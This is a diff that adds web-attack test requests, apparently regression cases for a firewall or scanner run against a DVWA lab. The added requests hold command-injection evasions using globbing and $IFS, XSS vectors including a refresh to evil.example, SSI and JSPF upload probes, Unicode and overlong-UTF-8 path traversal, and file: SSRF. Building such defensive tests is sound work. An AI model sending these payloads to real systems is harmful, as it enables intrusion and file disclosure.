@@ -6598,3 +6598,47 @@ GET /foo?=x&_hash=H
 #     signature itself. ---
 POST /api/xml header="Content-Type: application/json" body_file=payloads/symfony-xml-utf7-json.txt
 POST /api/xml header="Content-Type: application/x-www-form-urlencoded" body_file=payloads/symfony-xml-ebcdic-form.txt
+
+# --- Strix lab regressions: shell globbing, printenv, which, and $IFS command
+#     injection evasions proven against DVWA /vulnerabilities/exec/. ---
+POST /vulnerabilities/exec/ header="Content-Type: application/x-www-form-urlencoded" body="ip=127.0.0.1%3B%2Fusr%2Fbin%2Fi%3F&Submit=Submit"
+POST /vulnerabilities/exec/ header="Content-Type: application/x-www-form-urlencoded" body="ip=127.0.0.1%3B%2Fusr%2Fbin%2Fwh*ami&Submit=Submit"
+POST /vulnerabilities/exec/ header="Content-Type: application/x-www-form-urlencoded" body="ip=127.0.0.1%3B%2Fusr%2Fbin%2Fc%3Ft%20%2Fe%3Fc%2Fhostname&Submit=Submit"
+POST /vulnerabilities/exec/ header="Content-Type: application/x-www-form-urlencoded" body="ip=127.0.0.1%3B%2Fbin%2Fp%3Fng%20-c%201%20127.0.0.1&Submit=Submit"
+POST /vulnerabilities/exec/ header="Content-Type: application/x-www-form-urlencoded" body="ip=127.0.0.1%3B%2F%3F%3F%3F%2Fc%3Ft%20%2Fetc%2Fhostname&Submit=Submit"
+POST /vulnerabilities/exec/ header="Content-Type: application/x-www-form-urlencoded" body="ip=127.0.0.1%3Bprintenv&Submit=Submit"
+POST /vulnerabilities/exec/ header="Content-Type: application/x-www-form-urlencoded" body="ip=127.0.0.1%3Bwhich%20python3&Submit=Submit"
+POST /vulnerabilities/exec/ header="Content-Type: application/x-www-form-urlencoded" body="ip=127.0.0.1%3Bc%27a%27t%24IFS%2Fetc%2Fhostname&Submit=Submit"
+
+# --- Strix lab regressions: HTML5 quoted '>' tag-scan differential, window
+#     lifecycle event handlers, SMIL quoted '>', and <meta http-equiv=refresh>. ---
+GET /search?q=%3Cmeta%20http-equiv%3D%22refresh%22%20content%3D%220%3Burl%3D%23x%22%3E%3Cbody%20title%3D%22%3E%22%20onhashchange%3D%22document%5B%27title%27%5D%3D%27XSS%27%22%3E
+GET /search?q=%3Cbody%20title%3D%22%3E%22%20onhashchange%3D%22alert(1)%22%3E
+GET /search?q=%3Cdiv%20title%3D%22%3E%22%20oncustomnew%3D%22x%22%3E
+GET /search?q=%3Cdiv%20title%3D%22%3E%22oncustomnew%3D%22x%22%3E
+GET /search?q=%3Cdiv%20title%3D%27%3E%27%20oncustomnew%3D%27x%27%3E
+GET /search?q=%3Canimate%20title%3D%22%3E%22%20attributeName%3D%22onmouseover%22%20to%3D%221%22%3E
+GET /search?q=%3Cmeta%20http-equiv%3D%22refresh%22%20content%3D%220%3Burl%3Dhttps%3A%2F%2Fevil.example%22%3E
+
+# --- Strix lab regressions: SSI (.shtml/.shtm) and JSP fragment (.jspf) upload
+#     extensions, including trailing semicolon forms. ---
+POST /upload header="Content-Type: multipart/form-data; boundary=X" body_file=payloads/upload-ssi-shtml.txt
+POST /upload header="Content-Type: multipart/form-data; boundary=X" body_file=payloads/upload-ssi-shtm.txt
+POST /upload header="Content-Type: multipart/form-data; boundary=X" body_file=payloads/upload-ssi-shtml-trailing.txt
+POST /upload header="Content-Type: multipart/form-data; boundary=X" body_file=payloads/upload-jspf.txt
+POST /upload?filename=x.shtml
+POST /api/upload header="Content-Type: application/json" body="{\"filename\":\"x.jspf\"}"
+
+# --- Strix lab regressions: overlong UTF-8 and Unicode slash/dot lookalike
+#     path traversal, plus file: SSRF with Unicode/overlong slashes and url[]. ---
+GET /download?file=..%c1%9cetc%c1%9chostname
+GET /download?file=..%c0%afetc%c0%afhostname
+GET /download?file=%c0%ae%c0%ae%2fetc%2fhostname
+GET /download?file=..%ef%bc%8fetc%ef%bc%8fhostname
+GET /download?file=..%e2%88%95etc%e2%88%95hostname
+GET /download?file=..%e2%81%84etc%e2%81%84hostname
+GET /download?file=foo%ef%bc%8f..
+GET /download?file=%ef%bc%8e%ef%bc%8e%2fetc%2fhostname
+GET /fetch?address=file:%ef%bc%8f%ef%bc%8f%ef%bc%8fetc%ef%bc%8fhostname
+GET /fetch?address=file:%c1%9c%c1%9cetc%c1%9chostname
+GET /fetch?url[]=file:readme
